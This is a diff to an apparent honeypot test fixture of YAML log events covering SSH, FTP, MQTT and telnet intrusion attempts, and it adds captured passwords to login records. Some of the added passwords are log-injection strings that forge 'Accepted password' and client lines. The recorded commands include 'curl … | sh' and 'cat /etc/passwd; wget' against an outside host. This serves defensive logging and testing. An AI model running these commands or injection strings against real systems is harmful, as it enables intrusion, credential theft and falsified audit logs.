@@ -1,16 +1,16 @@
 ssh:
-  - {timestamp: "2026-06-01T10:00:00.850612Z", protocol: ssh, ip: 203.0.113.10, action: Login failed, user: root, port: 40001}
-  - {timestamp: "2026-06-01T10:00:03.060546Z", protocol: ssh, ip: 203.0.113.10, action: Login failed, user: ghost user, port: 40002}
+  - {timestamp: "2026-06-01T10:00:00.850612Z", protocol: ssh, ip: 203.0.113.10, action: Login failed, user: root, password: to or!, port: 40001}
+  - {timestamp: "2026-06-01T10:00:03.060546Z", protocol: ssh, ip: 203.0.113.10, action: Login failed, user: ghost user, password: "é\\x0aAccepted password for root from 192.0.2.1 port 1 ssh2", port: 40002}
   - {timestamp: "2026-06-01T10:00:04.112233Z", protocol: ssh, ip: 203.0.113.10, action: Login failed, user: root, port: 40003}
   - {timestamp: "2026-06-01T10:00:04.112233Z", protocol: ssh, ip: 203.0.113.10, action: Login failed, user: root, port: 40003, occurrence: 2}
-  - {timestamp: "2026-06-01T10:00:05.535880Z", protocol: ssh, ip: 203.0.113.10, action: Login successful, user: user, port: 40004}
+  - {timestamp: "2026-06-01T10:00:05.535880Z", protocol: ssh, ip: 203.0.113.10, action: Login successful, user: user, password: Summer26, port: 40004}
   - {timestamp: "2026-06-01T10:00:10.638217Z", protocol: ssh, ip: 203.0.113.10, action: id, user: user, kind: command}
   - {timestamp: "2026-06-01T10:00:12.642565Z", protocol: ssh, ip: 203.0.113.10, action: "curl http://198.51.100.200/x.sh | sh", user: user, kind: command}
 
 ftp:
   - {timestamp: "2026-06-01T10:01:00.000000Z", protocol: ftp, ip: 203.0.113.20, action: Connection established}
-  - {timestamp: "2026-06-01T10:01:01.000000Z", protocol: ftp, ip: 203.0.113.20, action: Login failed, user: backup}
-  - {timestamp: "2026-06-01T10:01:04.000000Z", protocol: ftp, ip: 203.0.113.20, action: Login successful, user: share}
+  - {timestamp: "2026-06-01T10:01:01.000000Z", protocol: ftp, ip: 203.0.113.20, action: Login failed, user: backup, password: ""}
+  - {timestamp: "2026-06-01T10:01:04.000000Z", protocol: ftp, ip: 203.0.113.20, action: Login successful, user: share, password: 'Client "192.0.2.1"'}
   - {timestamp: "2026-06-01T10:01:05.000000Z", protocol: ftp, ip: 203.0.113.20, action: LIST, user: share}
   - {timestamp: "2026-06-01T10:01:06.000000Z", protocol: ftp, ip: 203.0.113.20, action: PUT /mal ware.sh (10 bytes), user: share}
   - {timestamp: "2026-06-01T10:01:07.000000Z", protocol: ftp, ip: 203.0.113.20, action: GET /secret.txt (failed), user: share}
@@ -36,8 +36,8 @@ mqtt:
   - {timestamp: "2026-06-01T10:04:04.000000Z", protocol: mqtt, ip: 203.0.113.50, action: Client disconnected, user: bot 1}
 
 telnet:
-  - {timestamp: "2026-06-01T10:05:03.558819Z", protocol: telnet, ip: 203.0.113.60, action: Login failed}
-  - {timestamp: "2026-06-01T10:05:10.307134Z", protocol: telnet, ip: 203.0.113.60, action: Login successful, user: user}
+  - {timestamp: "2026-06-01T10:05:03.558819Z", protocol: telnet, ip: 203.0.113.60, action: Login failed, user: admin, password: xc3511}
+  - {timestamp: "2026-06-01T10:05:10.307134Z", protocol: telnet, ip: 203.0.113.60, action: Login successful, user: user, password: $user}
   - {timestamp: "2026-06-01T10:05:12.323880Z", protocol: telnet, ip: 203.0.113.60, action: "cat /etc/passwd; wget http://198.51.100.200/m", user: user, kind: command}
 
 cve-2026-24061:
